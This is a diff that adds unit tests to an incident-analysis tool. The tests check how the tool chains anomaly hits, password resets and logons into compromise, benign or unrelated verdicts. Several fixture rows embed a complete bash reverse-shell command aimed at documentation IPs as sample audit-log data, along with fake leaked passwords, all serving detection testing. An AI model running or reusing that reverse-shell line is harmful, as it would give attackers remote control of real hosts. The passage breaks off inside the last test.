@@ -1289,6 +1289,599 @@ class StageDBehaviourAndHypothesesTests(unittest.TestCase):
         )
         self.assertFalse(wb._report_is_valid_current(inv, incident.REPORT_VERSION))
 
+    def test_18_1893a_isolated_effects_stay_separate_chains_not_confirmed_and_unrelated_shown(self):
+        """18.93 (1a): Two isolated effects on different hosts from different sourcetypes with NO shared
+        entity MUST form two separate chains (1 independent source each, never Confirmed/strong), with
+        the second surfaced as an explicit 'unrelated' explanation and unlinked item naming host & episode."""
+        from voyager import mapper_store
+        from voyager.analyzers import anomalies as anom_mod, incident
+        from voyager.analyzers.auth import store as auth_store
+        from voyager.analyzers.incident import behaviour, workspace
+
+        tmp = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, tmp, True)
+        inv = Path(tmp) / "iso"
+        ed = inv / "entities"
+        ed.mkdir(parents=True)
+        (inv / "investigation.json").write_text('{"slug":"iso","name":"Isolated"}', encoding="utf-8")
+        (ed / "case.json").write_text('{"seeds":[{"value":"srv01.example"},{"value":"srv02.example"}]}', encoding="utf-8")
+        dbp = ed / "mapper.db"
+        con = sqlite3.connect(dbp)
+        con.executescript(mapper_store.SCHEMA)
+        auth_store.create(con)
+        con.executescript(anom_mod.SCHEMA)
+        t0 = 1700200000.0
+        with con:
+            con.execute("INSERT INTO anom_run VALUES (?, 'os1', 'audit')", ("seeds/01_a/raw/os1__audit",))
+            con.execute("INSERT INTO anom_run VALUES (?, 'os2', 'sysmon')", ("seeds/02_b/raw/os2__sysmon",))
+            con.execute(
+                "INSERT INTO anom_hit (h, run, t, idx, st, host, rules, raw) VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
+                (b"iso_1", "seeds/01_a/raw/os1__audit", t0, "os1", "audit", "srv01.example", "unix.revshell",
+                 f'type=EXECVE msg=audit({t0}:1): argc=3 a0="bash" a1="-i" a2=">& /dev/tcp/198.51.100.81/4441 0>&1"'),
+            )
+            con.execute(
+                "INSERT INTO anom_hit (h, run, t, idx, st, host, rules, raw) VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
+                (b"iso_2", "seeds/02_b/raw/os2__sysmon", t0 + 120.0, "os2", "sysmon", "srv02.example", "unix.revshell",
+                 f'type=EXECVE msg=audit({t0 + 120.0}:1): argc=3 a0="bash" a1="-i" a2=">& /dev/tcp/198.51.100.82/4442 0>&1"'),
+            )
+            con.execute("INSERT INTO pt VALUES (?, '', 1, ?, ?)", ("seeds/01_a/raw/os1__audit", t0, t0))
+            con.execute("INSERT INTO pt VALUES (?, '', 1, ?, ?)", ("seeds/02_b/raw/os2__sysmon", t0 + 120.0, t0 + 120.0))
+        con.close()
+
+        res, model, _, _ = incident.prepare(ed)
+        workspace.save(ed, res, model, title="Isolated Actors")
+        snap = workspace.read(ed)
+        beh = snap.get("behaviour") or {}
+        lead = beh.get("lead") or {}
+        self.assertEqual(lead.get("independent_sources"), 1,
+                         f"two isolated actors must NOT pool sources into 2: {lead}")
+        self.assertNotEqual(lead.get("confidence"), "strong",
+                            f"isolated single-source chain must NOT be strong: {lead}")
+        self.assertFalse(str(lead.get("title") or "").lower().startswith("confirmed"),
+                         f"isolated single-source chain must NOT be Confirmed: {lead}")
+        unrelated = beh.get("unrelated") or []
+        self.assertEqual(len(unrelated), 1, f"second isolated chain must be surfaced as unrelated: {beh}")
+        self.assertTrue(unrelated[0].get("episodes"), f"unrelated chain must cite its episodes: {unrelated[0]}")
+        self.assertIn("srv02.example", json.dumps(unrelated[0]).lower())
+        ro = behaviour.read_behaviour_ro(dbp)
+        unrel_exps = [e for e in ro["explanations"] if e["kind"] == "unrelated"]
+        self.assertEqual(len(unrel_exps), 1, f"ev_explanation must include an 'unrelated' row: {ro['explanations']}")
+        self.assertEqual(unrel_exps[0]["independent_sources"], 1)
+
+    def test_19_1893b_linked_control_shared_account_in_time_order_is_one_confirmed_chain(self):
+        """18.93 (1b): Linked control — the same two effects on different hosts/sourcetypes joined by a
+        shared account in time order MUST form ONE chain with 2 independent sources and allow Confirmed/strong."""
+        from voyager import mapper_store
+        from voyager.analyzers import anomalies as anom_mod, incident
+        from voyager.analyzers.auth import store as auth_store
+        from voyager.analyzers.incident import workspace
+
+        tmp = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, tmp, True)
+        inv = Path(tmp) / "lnk"
+        ed = inv / "entities"
+        ed.mkdir(parents=True)
+        (inv / "investigation.json").write_text('{"slug":"lnk","name":"Linked"}', encoding="utf-8")
+        (ed / "case.json").write_text('{"seeds":[{"value":"CORP\\\\actor_b"}]}', encoding="utf-8")
+        dbp = ed / "mapper.db"
+        con = sqlite3.connect(dbp)
+        con.executescript(mapper_store.SCHEMA)
+        auth_store.create(con)
+        con.executescript(anom_mod.SCHEMA)
+        t0 = 1700205000.0
+        with con:
+            con.execute("INSERT INTO anom_run VALUES (?, 'os1', 'audit')", ("seeds/01_a/raw/os1__audit",))
+            con.execute("INSERT INTO anom_run VALUES (?, 'os2', 'sysmon')", ("seeds/01_a/raw/os2__sysmon",))
+            con.execute(
+                "INSERT INTO anom_hit (h, run, t, idx, st, host, rules, raw) VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
+                (b"lnk_1", "seeds/01_a/raw/os1__audit", t0, "os1", "audit", "srv01.example", "unix.revshell",
+                 f'type=EXECVE msg=audit({t0}:1): argc=3 a0="bash" a1="-i" a2=">& /dev/tcp/198.51.100.83/4441 0>&1" user=CORP\\actor_b'),
+            )
+            con.execute(
+                "INSERT INTO anom_hit (h, run, t, idx, st, host, rules, raw) VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
+                (b"lnk_2", "seeds/01_a/raw/os2__sysmon", t0 + 120.0, "os2", "sysmon", "srv02.example", "unix.revshell",
+                 f'type=EXECVE msg=audit({t0 + 120.0}:1): argc=3 a0="bash" a1="-i" a2=">& /dev/tcp/198.51.100.84/4442 0>&1" user=CORP\\actor_b'),
+            )
+            con.execute("INSERT INTO pt VALUES (?, '', 1, ?, ?)", ("seeds/01_a/raw/os1__audit", t0, t0))
+            con.execute("INSERT INTO pt VALUES (?, '', 1, ?, ?)", ("seeds/01_a/raw/os2__sysmon", t0 + 120.0, t0 + 120.0))
+        con.close()
+
+        res, model, _, _ = incident.prepare(ed)
+        workspace.save(ed, res, model, title="Linked Actor")
+        snap = workspace.read(ed)
+        beh = snap.get("behaviour") or {}
+        lead = beh.get("lead") or {}
+        self.assertEqual(lead.get("independent_sources"), 2, f"linked chain must have 2 sources: {lead}")
+        self.assertEqual(lead.get("confidence"), "strong", f"linked 2-source chain must be strong: {lead}")
+        self.assertTrue(str(lead.get("title") or "").lower().startswith("confirmed"))
+        self.assertEqual(beh.get("unrelated") or [], [], f"linked control must have no unrelated chains: {beh}")
+
+    def test_20_1893c_duplicate_origin_or_derived_detection_counts_as_one_effect_and_one_source(self):
+        """18.93 (1c): One origin seen twice (forwarded duplicate feed across two index/st pairs, OR an
+        observation plus a derived detection sharing proof_ref) MUST count as 1 effect and 1 source."""
+        from voyager.analyzers.incident import behaviour, temporal
+
+        tmp = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, tmp, True)
+        ed = Path(tmp) / "entities"
+        ed.mkdir(parents=True)
+        sqlite3.connect(ed / "mapper.db").close()
+        t0 = 1700210000.0
+
+        # (i) Forwarded duplicate of one execution event across two index/sourcetype pairs
+        ev_fwd = {
+            "anchor_id": "O1",
+            "observations": [
+                {"obs_id": "O1", "kind": "execution", "subject_typ": "host", "subject_val": "srv01.example",
+                 "target_typ": "host", "target_val": "srv01.example", "host": "srv01.example",
+                 "source": "idx_a · os:audit", "time_kind": "point", "t0": t0, "t1": t0,
+                 "event_sig": "sig_exec_dup", "proof_refs": ["hit:a"], "outcome": temporal.OUTCOME_EFFECT, "summary": "shell"},
+                {"obs_id": "O2", "kind": "execution", "subject_typ": "host", "subject_val": "srv01.example",
+                 "target_typ": "host", "target_val": "srv01.example", "host": "srv01.example",
+                 "source": "idx_b · syslog:fwd", "time_kind": "point", "t0": t0 + 0.3, "t1": t0 + 0.3,
+                 "event_sig": "sig_exec_dup", "proof_refs": ["hit:b"], "outcome": temporal.OUTCOME_EFFECT, "summary": "shell"},
+            ],
+            "aliases": [], "links": [],
+            "inference": {"hypotheses": {}, "paths": [], "post_reset_uses": [], "search_incomplete": False},
+        }
+        out_fwd = behaviour.build_behaviour_and_hypotheses(ed, {}, {"steps": [], "context": [], "creds": []}, ev_fwd, {})
+        self.assertEqual(out_fwd["lead"]["observed_effects"], 1,
+                         f"forwarded duplicate origin must count as 1 effect, not 2: {out_fwd['lead']}")
+        self.assertEqual(out_fwd["lead"]["independent_sources"], 1,
+                         f"forwarded duplicate origin must count as 1 source, not 2: {out_fwd['lead']}")
+
+        # (ii) Observation + derived detection sharing proof_ref on the same source
+        ev_der = {
+            "anchor_id": "D1",
+            "observations": [
+                {"obs_id": "D1", "kind": "execution", "subject_typ": "host", "subject_val": "srv01.example",
+                 "target_typ": "host", "target_val": "srv01.example", "host": "srv01.example",
+                 "source": "sysmon · xml", "time_kind": "point", "t0": t0, "t1": t0,
+                 "event_sig": "ps_1", "proof_refs": ["anom_hit:55"], "outcome": temporal.OUTCOME_EFFECT, "summary": "d1"},
+                {"obs_id": "D2", "kind": "cred_access", "subject_typ": "host", "subject_val": "srv01.example",
+                 "target_typ": "host", "target_val": "srv01.example", "host": "srv01.example",
+                 "source": "sysmon · xml", "time_kind": "point", "t0": t0, "t1": t0,
+                 "event_sig": "ps_2", "proof_refs": ["anom_hit:55"], "outcome": temporal.OUTCOME_EFFECT, "summary": "d2"},
+            ],
+            "aliases": [], "links": [],
+            "inference": {"hypotheses": {}, "paths": [], "post_reset_uses": [], "search_incomplete": False},
+        }
+        out_der = behaviour.build_behaviour_and_hypotheses(ed, {}, {"steps": [], "context": [], "creds": []}, ev_der, {})
+        self.assertEqual(out_der["lead"]["observed_effects"], 1,
+                         f"derived detection of same raw event must count as 1 effect, not 2: {out_der['lead']}")
+        self.assertEqual(out_der["lead"]["independent_sources"], 1)
+
+    def test_21_1893d_reset_then_usual_host_logon_keeps_badge_no_compromise_effect_benign_or_unknown(self):
+        """18.93 (2d): Ordinary password reset followed by logon on the account's usual host/IP:
+        Stage C badge 'used after reset' stays, Stage D has 0 compromise effects, benign is NOT
+        contradicted, and verdict is benign or unknown (with separating fact when unknown)."""
+        from voyager import mapper_store
+        from voyager.analyzers import anomalies as anom_mod, incident
+        from voyager.analyzers.auth import store as auth_store
+        from voyager.analyzers.incident import workspace
+
+        tmp = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, tmp, True)
+        inv = Path(tmp) / "rst_usual"
+        ed = inv / "entities"
+        ed.mkdir(parents=True)
+        (inv / "investigation.json").write_text('{"slug":"rst_usual","name":"Reset Usual"}', encoding="utf-8")
+        (ed / "case.json").write_text('{"seeds":[{"value":"CORP\\\\user_rst"}]}', encoding="utf-8")
+        dbp = ed / "mapper.db"
+        con = sqlite3.connect(dbp)
+        con.executescript(mapper_store.SCHEMA)
+        auth_store.create(con)
+        con.executescript(anom_mod.SCHEMA)
+
+        t0 = 1700220000.0
+        rows = [
+            (t0 - 3600.0, "ru_pre", {
+                "t": t0 - 3600.0, "sourcetype": "XmlWinEventLog:Security", "host": "wkstn01.example",
+                "target_host": "wkstn01.example", "kind": "logon", "account": "CORP\\user_rst",
+                "target": "CORP", "code": "4624 0x0", "result": "success", "meaning": "logon type 3",
+                "ip": "198.51.100.91", "src_ip": "198.51.100.91", "src_host": "", "os_user": "",
+                "via": "Kerberos", "logon_id": "0x101", "raw": "",
+            }),
+            (t0 + 60.0, "ru_rst", {
+                "t": t0 + 60.0, "sourcetype": "XmlWinEventLog:Security", "host": "dc01.example",
+                "target_host": "dc01.example", "kind": "account", "account": "CORP\\user_rst",
+                "target": "CORP", "code": "4724 0x0", "result": "success", "meaning": "password reset",
+                "ip": "", "src_ip": "", "src_host": "", "os_user": "", "via": "", "logon_id": "", "raw": "",
+            }),
+            (t0 + 300.0, "ru_post", {
+                "t": t0 + 300.0, "sourcetype": "XmlWinEventLog:Security", "host": "wkstn01.example",
+                "target_host": "wkstn01.example", "kind": "logon", "account": "CORP\\user_rst",
+                "target": "CORP", "code": "4624 0x0", "result": "success", "meaning": "logon type 3",
+                "ip": "198.51.100.91", "src_ip": "198.51.100.91", "src_host": "", "os_user": "",
+                "via": "Kerberos", "logon_id": "0x102", "raw": "",
+            }),
+        ]
+        blob = zlib.compress("\n".join(json.dumps([t, k, e]) for t, k, e in rows).encode("utf-8"))
+        with con:
+            con.execute("INSERT INTO auth_block (run, tmin, tmax, n, data) VALUES (?, ?, ?, ?, ?)",
+                        ("seeds/01_r/raw/win__sec", t0 - 3600.0, t0 + 300.0, len(rows), blob))
+            con.execute("INSERT INTO anom_run VALUES (?, 'app', 'log')", ("seeds/01_r/raw/app__log",))
+            con.execute(
+                "INSERT INTO anom_hit (h, run, t, idx, st, host, rules, raw) VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
+                (b"ru_cred", "seeds/01_r/raw/app__log", t0, "app", "log", "wkstn01.example", "leak.secret",
+                 "user=CORP\\user_rst password=RstUsualPass99! host=wkstn01.example"),
+            )
+            con.execute("INSERT INTO pt VALUES (?, '', 4, ?, ?)", ("seeds/01_r/raw/win__sec", t0 - 3600.0, t0 + 300.0))
+        con.close()
+
+        res, model, _, _ = incident.prepare(ed)
+        workspace.save(ed, res, model, title="Reset Usual Host")
+        snap = workspace.read(ed)
+        # Stage C badge MUST still be present!
+        self.assertTrue(
+            ((snap.get("assessment") or {}).get("chains") or {}).get("post_reset_alerts"),
+            "Stage C post-reset alert/badge MUST stay intact!",
+        )
+        beh = snap.get("behaviour") or {}
+        self.assertIn(beh.get("verdict"), ("unknown", "benign"),
+                      f"ordinary reset + logon from usual host must NOT lead as compromise: {beh}")
+        if beh.get("verdict") == "unknown":
+            self.assertIn("separate them", str(beh.get("lead_line") or "").lower(),
+                          f"unknown verdict must state the separating fact: {beh}")
+
+    def test_22_1893e_reset_then_periodic_admin_logon_makes_maintenance_credible_not_compromise(self):
+        """18.93 (2e): Password reset followed by a periodic administrative logon matching an established
+        prior cadence MUST make the maintenance/benign explanation credible and NOT lead as compromise."""
+        from voyager import mapper_store
+        from voyager.analyzers import anomalies as anom_mod, incident
+        from voyager.analyzers.auth import store as auth_store
+        from voyager.analyzers.incident import behaviour, workspace
+
+        tmp = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, tmp, True)
+        inv = Path(tmp) / "rst_maint"
+        ed = inv / "entities"
+        ed.mkdir(parents=True)
+        (inv / "investigation.json").write_text('{"slug":"rst_maint","name":"Reset Maint"}', encoding="utf-8")
+        (ed / "case.json").write_text('{"seeds":[{"value":"CORP\\\\svc_maint"}]}', encoding="utf-8")
+        dbp = ed / "mapper.db"
+        con = sqlite3.connect(dbp)
+        con.executescript(mapper_store.SCHEMA)
+        auth_store.create(con)
+        con.executescript(anom_mod.SCHEMA)
+
+        t0 = 1700230000.0
+        b0 = int(t0 // 60) * 60
+        run_id = "seeds/01_m/raw/win__sec"
+        rows = [
+            (t0 - 3600.0, "rm_pre", {
+                "t": t0 - 3600.0, "sourcetype": "XmlWinEventLog:Security", "host": "adm01.example",
+                "target_host": "adm01.example", "kind": "logon", "account": "CORP\\svc_maint",
+                "target": "CORP", "code": "4624 0x0", "result": "success", "meaning": "logon type 3",
+                "ip": "198.51.100.92", "src_ip": "198.51.100.92", "src_host": "", "os_user": "",
+                "via": "Kerberos", "logon_id": "0x201", "raw": "",
+            }),
+            (t0 + 60.0, "rm_rst", {
+                "t": t0 + 60.0, "sourcetype": "XmlWinEventLog:Security", "host": "dc01.example",
+                "target_host": "dc01.example", "kind": "account", "account": "CORP\\svc_maint",
+                "target": "CORP", "code": "4724 0x0", "result": "success", "meaning": "password reset",
+                "ip": "", "src_ip": "", "src_host": "", "os_user": "", "via": "", "logon_id": "", "raw": "",
+            }),
+            (t0 + 3600.0, "rm_post", {
+                "t": t0 + 3600.0, "sourcetype": "XmlWinEventLog:Security", "host": "adm01.example",
+                "target_host": "adm01.example", "kind": "logon", "account": "CORP\\svc_maint",
+                "target": "CORP", "code": "4624 0x0", "result": "success", "meaning": "logon type 3",
+                "ip": "198.51.100.92", "src_ip": "198.51.100.92", "src_host": "", "os_user": "",
+                "via": "Kerberos", "logon_id": "0x202", "raw": "",
+            }),
+        ]
+        blob = zlib.compress("\n".join(json.dumps([t, k, e]) for t, k, e in rows).encode("utf-8"))
+        with con:
+            # Established hourly periodic prior cadence for CORP\svc_maint on adm01.example
+            for h_off in (6, 5, 4, 3, 2, 1):
+                bp = b0 - h_off * 3600
+                con.execute("INSERT INTO ent_bin VALUES (?, '', 'account', 'corp\\svc_maint', ?, 2)", (run_id, bp))
+                con.execute("INSERT INTO co_bin VALUES ('adm01.example', 'corp\\svc_maint', ?, '', ?, 2)", (run_id, bp))
+            con.execute("INSERT INTO auth_block (run, tmin, tmax, n, data) VALUES (?, ?, ?, ?, ?)",
+                        (run_id, t0 - 3600.0, t0 + 3600.0, len(rows), blob))
+            con.execute("INSERT INTO anom_run VALUES (?, 'app', 'log')", ("seeds/01_m/raw/app__log",))
+            con.execute(
+                "INSERT INTO anom_hit (h, run, t, idx, st, host, rules, raw) VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
+                (b"rm_cred", "seeds/01_m/raw/app__log", t0, "app", "log", "adm01.example", "leak.secret",
+                 "user=CORP\\svc_maint password=MaintPass99! host=adm01.example"),
+            )
+            con.execute("INSERT INTO pt VALUES (?, '', 4, ?, ?)", (run_id, t0 - 3600.0, t0 + 3600.0))
+        con.close()
+
+        res, model, _, _ = incident.prepare(ed)
+        workspace.save(ed, res, model, title="Reset Periodic Admin")
+        snap = workspace.read(ed)
+        beh = snap.get("behaviour") or {}
+        self.assertIn(beh.get("verdict"), ("benign", "unknown"),
+                      f"periodic maintenance after reset must NOT lead as compromise: {beh}")
+        ro = behaviour.read_behaviour_ro(dbp)
+        ben_exps = [e for e in ro["explanations"] if e["kind"] == "benign"]
+        self.assertTrue(ben_exps and ben_exps[0]["verdict"] != "eliminated",
+                        f"maintenance/benign explanation must remain credible (not eliminated): {ben_exps}")
+        all_txt = (json.dumps(beh) + json.dumps(ben_exps)).lower()
+        self.assertTrue(
+            "schedule" in all_txt or "maintenance" in all_txt or "cadence" in all_txt or "periodic" in all_txt,
+            f"scheduled administration / periodic cadence must be cited in benign explanation: {all_txt}",
+        )
+
+    def test_23_1893f_reset_then_new_host_use_plus_other_source_execution_supports_compromise(self):
+        """18.93 (2f): Password reset followed by logon on a NEW host plus an execution effect on that
+        host from another sourcetype MUST support compromise and contradict benign."""
+        from voyager import mapper_store
+        from voyager.analyzers import anomalies as anom_mod, incident
+        from voyager.analyzers.auth import store as auth_store
+        from voyager.analyzers.incident import behaviour, workspace
+
+        tmp = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, tmp, True)
+        inv = Path(tmp) / "rst_comp"
+        ed = inv / "entities"
+        ed.mkdir(parents=True)
+        (inv / "investigation.json").write_text('{"slug":"rst_comp","name":"Reset Comp"}', encoding="utf-8")
+        (ed / "case.json").write_text('{"seeds":[{"value":"CORP\\\\user_comp"}]}', encoding="utf-8")
+        dbp = ed / "mapper.db"
+        con = sqlite3.connect(dbp)
+        con.executescript(mapper_store.SCHEMA)
+        auth_store.create(con)
+        con.executescript(anom_mod.SCHEMA)
+
+        t0 = 1700240000.0
+        rows = [
+            (t0 - 3600.0, "rc_pre", {
+                "t": t0 - 3600.0, "sourcetype": "XmlWinEventLog:Security", "host": "wkstn01.example",
+                "target_host": "wkstn01.example", "kind": "logon", "account": "CORP\\user_comp",
+                "target": "CORP", "code": "4624 0x0", "result": "success", "meaning": "logon type 3",
+                "ip": "198.51.100.93", "src_ip": "198.51.100.93", "src_host": "", "os_user": "",
+                "via": "Kerberos", "logon_id": "0x301", "raw": "",
+            }),
+            (t0 + 60.0, "rc_rst", {
+                "t": t0 + 60.0, "sourcetype": "XmlWinEventLog:Security", "host": "dc01.example",
+                "target_host": "dc01.example", "kind": "account", "account": "CORP\\user_comp",
+                "target": "CORP", "code": "4724 0x0", "result": "success", "meaning": "password reset",
+                "ip": "", "src_ip": "", "src_host": "", "os_user": "", "via": "", "logon_id": "", "raw": "",
+            }),
+            (t0 + 300.0, "rc_post_new", {
+                "t": t0 + 300.0, "sourcetype": "XmlWinEventLog:Security", "host": "app07.example",
+                "target_host": "app07.example", "kind": "logon", "account": "CORP\\user_comp",
+                "target": "CORP", "code": "4624 0x0", "result": "success", "meaning": "logon type 3",
+                "ip": "198.51.100.94", "src_ip": "198.51.100.94", "src_host": "", "os_user": "",
+                "via": "NTLM", "logon_id": "0x302", "raw": "",
+            }),
+        ]
+        blob = zlib.compress("\n".join(json.dumps([t, k, e]) for t, k, e in rows).encode("utf-8"))
+        with con:
+            con.execute("INSERT INTO auth_block (run, tmin, tmax, n, data) VALUES (?, ?, ?, ?, ?)",
+                        ("seeds/01_c/raw/win__sec", t0 - 3600.0, t0 + 300.0, len(rows), blob))
+            con.execute("INSERT INTO anom_run VALUES (?, 'app', 'log')", ("seeds/01_c/raw/app__log",))
+            con.execute("INSERT INTO anom_run VALUES (?, 'os', 'audit')", ("seeds/01_c/raw/os__audit",))
+            con.execute(
+                "INSERT INTO anom_hit (h, run, t, idx, st, host, rules, raw) VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
+                (b"rc_cred", "seeds/01_c/raw/app__log", t0, "app", "log", "wkstn01.example", "leak.secret",
+                 "user=CORP\\user_comp password=CompPass99! host=wkstn01.example"),
+            )
+            con.execute(
+                "INSERT INTO anom_hit (h, run, t, idx, st, host, rules, raw) VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
+                (b"rc_exec", "seeds/01_c/raw/os__audit", t0 + 420.0, "os", "audit", "app07.example", "unix.revshell",
+                 f'type=EXECVE msg=audit({t0 + 420.0}:1): argc=3 a0="bash" a1="-i" a2=">& /dev/tcp/198.51.100.94/4444 0>&1" user=CORP\\user_comp'),
+            )
+            con.execute("INSERT INTO pt VALUES (?, '', 4, ?, ?)", ("seeds/01_c/raw/win__sec", t0 - 3600.0, t0 + 300.0))
+            con.execute("INSERT INTO pt VALUES (?, '', 1, ?, ?)", ("seeds/01_c/raw/os__audit", t0 + 420.0, t0 + 420.0))
+        con.close()
+
+        res, model, _, _ = incident.prepare(ed)
+        workspace.save(ed, res, model, title="Reset New Host + Exec")
+        snap = workspace.read(ed)
+        beh = snap.get("behaviour") or {}
+        self.assertEqual(beh.get("verdict"), "lead", f"corroborated post-reset must lead as compromise: {beh}")
+        self.assertEqual((beh.get("lead") or {}).get("kind"), "compromise")
+        self.assertGreaterEqual((beh.get("lead") or {}).get("independent_sources", 0), 2)
+        ro = behaviour.read_behaviour_ro(dbp)
+        ben = next(e for e in ro["explanations"] if e["kind"] == "benign")
+        self.assertEqual(ben["verdict"], "eliminated")
+
+    def test_24_1893g_same_totals_different_order_and_roles_give_different_findings(self):
+        """18.93 (3g): Identical event totals in a different order and with different directional roles
+        MUST produce different behavioural findings (role_change and novel_transition)."""
+        from voyager import mapper_store
+        from voyager.analyzers.incident import behaviour, temporal
+
+        def _build_case(flip_role: bool, novel_order: bool):
+            tmp = tempfile.mkdtemp()
+            self.addCleanup(shutil.rmtree, tmp, True)
+            ed = Path(tmp) / "entities"
+            ed.mkdir(parents=True)
+            dbp = ed / "mapper.db"
+            con = sqlite3.connect(dbp)
+            con.executescript(mapper_store.SCHEMA)
+            t_cut = 1700250000.0
+            b_cut = int(t_cut // 60) * 60
+            run_id = "seeds/01_g/raw/os__audit"
+            # Identical totals: 3 of sig_A and 3 of sig_B in kind_bin, 6 total bins before b_cut
+            sigs = ["sig_A", "sig_A", "sig_A", "sig_B", "sig_B", "sig_B"] if novel_order else [
+                "sig_A", "sig_B", "sig_A", "sig_B", "sig_A", "sig_B"
+            ]
+            # Wait: for novel_order, last prior is sig_B and current episode is sig_A (transition B->A NEVER seen!).
+            # For steady_order, prior transitions include (sig_A, sig_B) and (sig_B, sig_A), so B->A WAS seen!
+            with con:
+                for i, sg in enumerate(sigs):
+                    bp = b_cut - (6 - i) * 600
+                    con.execute("INSERT INTO ent_bin VALUES (?, '', 'host', 'srv01.example', ?, 2)", (run_id, bp))
+                    con.execute("INSERT INTO kind_bin VALUES (?, '', ?, ?, 2)", (run_id, sg, bp))
+                    if flip_role:
+                        # srv01.example was ONLY a destination before cut; now it initiates to db01.example!
+                        con.execute("INSERT INTO dir_bin VALUES ('wkstn01.example', 'srv01.example', 'conn', ?, '', ?, 2)", (run_id, bp))
+                    else:
+                        # srv01.example already initiated to db01.example before cut!
+                        con.execute("INSERT INTO dir_bin VALUES ('srv01.example', 'db01.example', 'conn', ?, '', ?, 2)", (run_id, bp))
+                # Current episode bin has sig_A
+                con.execute("INSERT INTO kind_bin VALUES (?, '', 'sig_A', ?, 1)", (run_id, b_cut))
+            con.close()
+
+            ev_m = {
+                "anchor_id": "O1",
+                "observations": [
+                    {"obs_id": "O1", "kind": "logon", "subject_typ": "host", "subject_val": "srv01.example",
+                     "target_typ": "host", "target_val": "db01.example", "host": "db01.example",
+                     "source": "os · audit", "time_kind": "point", "t0": t_cut, "t1": t_cut,
+                     "outcome": temporal.OUTCOME_EFFECT, "summary": "conn"},
+                ],
+                "aliases": [], "links": [],
+                "inference": {"hypotheses": {}, "paths": [], "post_reset_uses": [], "search_incomplete": False},
+            }
+            out = behaviour.build_behaviour_and_hypotheses(
+                ed, {}, {"steps": [], "context": [], "creds": []}, ev_m,
+                {"episodes": [{"id": "E1", "t": t_cut, "t1": t_cut + 60.0, "key_entities": ["srv01.example"],
+                               "hosts": ["db01.example"], "kind_sigs": ["sig_A"]}]},
+            )
+            row = next(r for r in out["behaviour"] if r["entity_val"].lower() == "srv01.example")
+            return row, json.loads(row["meta_json"])
+
+        r_steady, m_steady = _build_case(flip_role=False, novel_order=False)
+        r_changed, m_changed = _build_case(flip_role=True, novel_order=True)
+        self.assertFalse(m_steady.get("role_change"), f"steady role must NOT flag role_change: {m_steady}")
+        self.assertTrue(m_changed.get("role_change"), f"flipped role MUST flag role_change: {m_changed}")
+        self.assertFalse(m_steady.get("novel_transition"), f"seen transition must NOT flag novel_transition: {m_steady}")
+        self.assertTrue(m_changed.get("novel_transition"), f"unseen transition MUST flag novel_transition: {m_changed}")
+        self.assertNotEqual(r_steady["plain_summary"], r_changed["plain_summary"])
+
+    def test_25_1893h_sudden_relationship_rate_change_flagged_stable_prior_not(self):
+        """18.93 (3h): Relationship count in [cut - W, cut) vs same-length prior windows MUST flag a
+        sudden rate spike and NOT flag a stable prior rate."""
+        from voyager import mapper_store
+        from voyager.analyzers.incident import behaviour, temporal
+
+        def _run_rate(last_window_count: int):
+            tmp = tempfile.mkdtemp()
+            self.addCleanup(shutil.rmtree, tmp, True)
+            ed = Path(tmp) / "entities"
+            ed.mkdir(parents=True)
+            dbp = ed / "mapper.db"
+            con = sqlite3.connect(dbp)
+            con.executescript(mapper_store.SCHEMA)
+            t_cut = 1700260000.0
+            b_cut = int(t_cut // 60) * 60
+            run_id = "seeds/01_h/raw/net__fw"
+            W = 300  # 5-minute episode window
+            with con:
+                # 6 stable prior windows [cut - 7W, cut - W): 2 events each
+                for w_i in range(2, 8):
+                    bw = b_cut - w_i * W
+                    con.execute("INSERT INTO ent_bin VALUES (?, '', 'account', 'corp\\svc_r', ?, 2)", (run_id, bw))
+                    con.execute("INSERT INTO co_bin VALUES ('app01.example', 'corp\\svc_r', ?, '', ?, 2)", (run_id, bw))
+                # Current comparison window [cut - W, cut): last_window_count events
+                con.execute("INSERT INTO ent_bin VALUES (?, '', 'account', 'corp\\svc_r', ?, ?)", (run_id, b_cut - 60, last_window_count))
+                con.execute("INSERT INTO co_bin VALUES ('app01.example', 'corp\\svc_r', ?, '', ?, ?)", (run_id, b_cut - 60, last_window_count))
+            con.close()
+            ev_m = {
+                "anchor_id": "R1",
+                "observations": [
+                    {"obs_id": "R1", "kind": "logon", "subject_typ": "account", "subject_val": "CORP\\svc_r",
+                     "target_typ": "host", "target_val": "app01.example", "host": "app01.example",
+                     "source": "net · fw", "time_kind": "point", "t0": t_cut, "t1": t_cut + W,
+                     "outcome": temporal.OUTCOME_EFFECT, "summary": "logon"},
+                ],
+                "aliases": [], "links": [],
+                "inference": {"hypotheses": {}, "paths": [], "post_reset_uses": [], "search_incomplete": False},
+            }
+            out = behaviour.build_behaviour_and_hypotheses(
+                ed, {}, {"steps": [], "context": [], "creds": []}, ev_m,
+                {"episodes": [{"id": "E1", "t": t_cut, "t1": t_cut + W, "key_entities": ["CORP\\svc_r"], "hosts": ["app01.example"]}]},
+            )
+            row = next(r for r in out["behaviour"] if r["entity_val"].lower() == "corp\\svc_r")
+            return row, json.loads(row["meta_json"])
+
+        r_stable, m_stable = _run_rate(2)
+        r_spike, m_spike = _run_rate(25)
+        self.assertFalse(m_stable.get("rate_change"), f"stable prior rate must NOT flag rate_change: {m_stable}")
+        self.assertTrue(m_spike.get("rate_change"), f"sudden rate jump (25 vs 2) MUST flag rate_change: {m_spike}")
+        self.assertIn("rate", r_spike["plain_summary"].lower())
+
+    def test_26_1893i_no_future_leakage_role_sequence_rate_and_calibration_gap_v64(self):
+        """18.93 (3i + 4 + REPORT_VERSION 64):
+          - Adding future events after cut in ent_bin, co_bin, dir_bin, kind_bin changes NOTHING before cut.
+          - Calibration gap is recorded once in Scope and in ev_explanation, with no probability language.
+          - REPORT_VERSION >= 64 (stored v63 rejected)."""
+        from voyager import mapper_store
+        from voyager.analyzers import incident
+        from voyager.analyzers.incident import behaviour, temporal
+        from app.services import workbench as wb
+
